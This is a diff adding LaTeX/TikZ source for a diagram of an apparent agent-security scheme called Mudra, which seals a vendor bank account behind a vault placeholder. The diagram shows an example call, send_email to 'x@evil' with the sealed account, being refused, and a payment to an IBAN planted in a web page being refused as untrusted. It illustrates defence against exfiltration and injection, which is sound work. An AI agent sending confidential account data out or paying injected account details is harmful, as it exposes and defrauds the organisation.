@@ -1,0 +1,44 @@
+%% Mudra diagrams. Build: xelatex sealed-values.tex && pdftocairo -svg sealed-values.pdf ../sealed-values.svg
+\documentclass[border=6pt,11pt]{standalone}
+\usepackage{fontspec}
+\setmainfont{Charter}
+\setsansfont{Avenir Next}
+\setmonofont{Menlo}[Scale=0.84]
+\usepackage[dvipsnames]{xcolor}
+\usepackage{tikz}
+\usetikzlibrary{arrows.meta,positioning,fit,backgrounds,calc,shapes.misc}
+\definecolor{ink}{HTML}{14201E}
+\definecolor{teal}{HTML}{0E7C6B}
+\definecolor{tealsoft}{HTML}{E3F2EF}
+\definecolor{seal}{HTML}{8A5A12}
+\definecolor{sealsoft}{HTML}{F6EEDF}
+\definecolor{allow}{HTML}{13804F}
+\definecolor{monitor}{HTML}{1D6FB8}
+\definecolor{stepup}{HTML}{B86A00}
+\definecolor{block}{HTML}{C8283B}
+\definecolor{line}{HTML}{C9D3D0}
+\definecolor{muted}{HTML}{5B6B68}
+\tikzset{
+  box/.style={draw=line,rounded corners=3pt,fill=white,align=center,font=\sffamily\footnotesize,inner sep=3pt},
+  stg/.style={box,fill=tealsoft,draw=teal!60,minimum height=6.2mm},
+  sealbox/.style={box,fill=sealsoft,draw=seal!60},
+  zone/.style={rounded corners=5pt,inner sep=5pt,font=\sffamily\scriptsize\bfseries},
+  flow/.style={-{Stealth[length=2mm]},line width=0.7pt,color=ink!80},
+  num/.style={circle,fill=teal,text=white,font=\sffamily\tiny\bfseries,inner sep=1pt,minimum size=3.4mm},
+}
+
+\newcommand{\sig}[1]{\texttt{\small #1}}
+\begin{document}\pagecolor{white}
+\begin{tikzpicture}[node distance=2.5mm and 3.2mm]
+\node[box,minimum width=3.1cm] (o) {\texttt{list\_vendors} output\\\texttt{bank\_account: DE89 3704\ldots}};
+\node[sealbox,right=of o,minimum width=3.2cm] (v) {\textbf{vault}: \texttt{[BANK\_ACCOUNT\_1]}\\= DE89\ldots{} $\cdot$ V-10 $\cdot$ trusted\\Confidential $\cdot$ finance.vendors};
+\node[box,right=of v,minimum width=2.9cm] (a) {agent reads\\\texttt{bank\_account: [BANK\_ACCOUNT\_1]}};
+\node[stg,below=6mm of o,minimum width=3.1cm,fill=allow!10,draw=allow] (ok) {\texttt{create\_payment(INV-1043,}\\\texttt{[BANK\_ACCOUNT\_1])} $\to$ \textcolor{allow}{\textbf{unsealed}}};
+\node[stg,below=6mm of v,minimum width=3.2cm,fill=block!8,draw=block] (no) {\texttt{send\_email(to=x@evil,}\\\texttt{[BANK\_ACCOUNT\_1])} $\to$ \textcolor{block}{\textbf{refused}}};
+\node[stg,below=6mm of a,minimum width=2.9cm,fill=block!8,draw=block] (un) {IBAN planted in a web page\\$\to$ \texttt{[BANK\_ACCOUNT\_3]}, \emph{untrusted}\\payment to it \textcolor{block}{\textbf{refused}}};
+\draw[flow] (o) -- (v); \draw[flow] (v) -- (a);
+\draw[flow] (a.south) -- ++(0,-2mm) -| (ok.north);
+\draw[flow] (a.south) -- ++(0,-2mm) -| (no.north);
+\draw[flow] (a.south) -- (un.north);
+\end{tikzpicture}
+\end{document}
